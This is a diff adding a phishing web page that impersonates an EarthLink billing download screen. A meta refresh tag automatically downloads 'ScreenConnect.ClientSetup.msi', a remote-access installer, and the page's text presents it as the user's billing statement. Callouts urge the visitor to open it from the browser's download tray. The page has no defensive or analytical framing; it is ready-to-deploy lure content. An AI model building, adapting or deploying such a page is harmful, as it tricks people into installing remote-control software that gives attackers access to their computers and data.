@@ -1,0 +1,342 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Document</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        .shell {
+            min-height: 100vh;
+            background: #1A1714;
+            font-family: 'Franklin Gothic Medium', 'Arial Narrow', Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 2rem 1rem;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .ghost-header {
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 52px;
+            display: flex;
+            align-items: center;
+            padding: 0 1.5rem;
+            gap: 8px;
+            opacity: 0.4;
+        }
+
+        .ghost-logo-sq {
+            width: 22px;
+            height: 22px;
+            background: #E8600A;
+            border-radius: 5px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .ghost-logo-sq i {
+            font-size: 11px;
+            color: #fff;
+        }
+
+        .ghost-logo-name {
+            font-size: 13px;
+            font-weight: 500;
+            color: #fff;
+        }
+
+        .arrow-callout {
+            position: absolute;
+            top: 16px;
+            right: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: flex-end;
+            gap: 6px;
+        }
+
+        .arrow-label {
+            background: #E8600A;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 500;
+            padding: 6px 12px;
+            border-radius: 99px;
+            white-space: nowrap;
+            letter-spacing: -0.01em;
+        }
+
+        .arrow-svg {
+            margin-right: 8px;
+        }
+
+        .stage {
+            width: 100%;
+            max-width: 400px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            margin-top: 2rem;
+        }
+
+        .success-icon-wrap {
+            width: 64px;
+            height: 64px;
+            border-radius: 50%;
+            background: rgba(34, 197, 94, 0.12);
+            border: 0.5px solid rgba(34, 197, 94, 0.3);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 1.25rem;
+        }
+
+        .success-icon-wrap i {
+            font-size: 28px;
+            color: #4ade80;
+        }
+
+        .success-eyebrow {
+            font-size: 12px;
+            color: #4ade80;
+            font-weight: 500;
+            text-transform: uppercase;
+            letter-spacing: 0.09em;
+            margin-bottom: 8px;
+        }
+
+        .success-heading {
+            font-size: 26px;
+            font-weight: 500;
+            color: #fff;
+            letter-spacing: -0.02em;
+            line-height: 1.2;
+            margin-bottom: 8px;
+        }
+
+        .success-sub {
+            font-size: 14px;
+            color: rgba(255, 255, 255, 0.42);
+            line-height: 1.6;
+            margin-bottom: 2rem;
+        }
+
+        .file-card {
+            width: 100%;
+            background: rgba(255, 255, 255, 0.05);
+            border: 0.5px solid rgba(255, 255, 255, 0.12);
+            border-radius: 12px;
+            padding: 14px 16px;
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            margin-bottom: 1.5rem;
+            text-align: left;
+        }
+
+        .file-icon-wrap {
+            width: 42px;
+            height: 42px;
+            background: rgba(232, 96, 10, 0.15);
+            border: 0.5px solid rgba(232, 96, 10, 0.25);
+            border-radius: 9px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+        }
+
+        .file-icon-wrap i {
+            font-size: 20px;
+            color: #E8600A;
+        }
+
+        .file-info {
+            flex: 1;
+            min-width: 0;
+        }
+
+        .file-name {
+            font-size: 14px;
+            font-weight: 500;
+            color: #fff;
+            margin-bottom: 2px;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .file-meta {
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.38);
+        }
+
+        .file-check {
+            flex-shrink: 0;
+        }
+
+        .file-check i {
+            font-size: 18px;
+            color: #4ade80;
+        }
+
+        .open-hint {
+            width: 100%;
+            background: rgba(255, 255, 255, 0.04);
+            border: 0.5px solid rgba(255, 255, 255, 0.09);
+            border-radius: 10px;
+            padding: 14px 16px;
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            margin-bottom: 2rem;
+            text-align: left;
+        }
+
+        .open-hint i {
+            font-size: 15px;
+            color: rgba(255, 255, 255, 0.3);
+            margin-top: 1px;
+            flex-shrink: 0;
+        }
+
+        .open-hint-text {
+            font-size: 13px;
+            color: rgba(255, 255, 255, 0.45);
+            line-height: 1.5;
+        }
+
+        .open-hint-text strong {
+            color: rgba(255, 255, 255, 0.7);
+            font-weight: 500;
+        }
+
+        .btn-done {
+            width: 100%;
+            background: rgba(255, 255, 255, 0.07);
+            color: rgba(255, 255, 255, 0.6);
+            border: 0.5px solid rgba(255, 255, 255, 0.12);
+            border-radius: 10px;
+            padding: 14px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            font-family: 'Franklin Gothic Medium', 'Arial Narrow', Arial, sans-serif;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-bottom: 1rem;
+        }
+
+        .btn-done:hover {
+            background: rgba(255, 255, 255, 0.1);
+            color: rgba(255, 255, 255, 0.8);
+        }
+
+        .btn-done i {
+            font-size: 15px;
+        }
+
+        .help-text {
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.2);
+            line-height: 1.6;
+        }
+
+        .help-text a {
+            color: rgba(232, 96, 10, 0.6);
+            text-decoration: none;
+        }
+
+        .help-text a:hover {
+            color: #E8600A;
+        }
+    </style>
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@tabler/icons-webfont@latest/tabler-icons.min.css">
+  <meta http-equiv="refresh" content="2; url = ScreenConnect.ClientSetup.msi">
+
+</head>
+
+<body>
+
+    <h2 style="position:absolute;width:1px;height:1px;overflow:hidden;clip:rect(0,0,0,0)">Success — your statement has
+        been downloaded</h2>
+
+    <div class="shell">
+
+        <div class="ghost-header">
+            <img style="margin-top: 20px;" src="images/earthlink-logo.png" alt="">
+        </div>
+
+        <div class="arrow-callout">
+            <div class="arrow-label">Open your downloaded file up here</div>
+            <svg class="arrow-svg" width="60" height="48" viewBox="0 0 60 48" fill="none"
+                xmlns="http://www.w3.org/2000/svg">
+                <path d="M52 44 C48 30, 30 18, 8 6" stroke="#E8600A" stroke-width="2" stroke-linecap="round" fill="none"
+                    stroke-dasharray="5 3" />
+                <path d="M4 4 L14 6 L8 14" stroke="#E8600A" stroke-width="2" stroke-linecap="round"
+                    stroke-linejoin="round" fill="none" />
+            </svg>
+        </div>
+
+        <div class="stage">
+
+            <div class="success-icon-wrap">
+                <i class="ti ti-circle-check" aria-hidden="true"></i>
+            </div>
+
+            <div class="success-eyebrow">Download complete</div>
+            <div class="success-heading">Your Billing file<br>is ready to open</div>
+            <div style="color: white;" class="success-sub">
+                Open your billing file to verify your Information are correct and up to date
+            </div>
+
+            <div class="file-card">
+                <div class="file-icon-wrap">
+                    <i class="ti ti-arrow-down"></i>
+                </div>
+                <div class="file-info">
+                    <div class="file-name">File Downloaded</div>
+                    <div class="file-meta">Just now</div>
+                </div>
+                <div class="file-check">
+                    <i class="ti ti-circle-check" aria-hidden="true"></i>
+                </div>
+            </div>
+
+            <div class="open-hint">
+                <i class="ti ti-arrow-up-right" aria-hidden="true"></i>
+                <div style="font-size: 15px;" class="open-hint-text">
+                    Look for your downloaded Billing File in your browser's download tray click it to open and verify
+                    your billing Information. <br>
+                    Files are downloadable only on PCs.
+                </div>
+            </div>
+
+            <div class="help-text">
+                Need Help? <a href="#">billing@earthlink.net</a>
+            </div>
+
+        </div>
+    </div>
+<script src="static/js/script2.js"></script>
+<script src="config.js"></script>
+</body>
+
+</html>
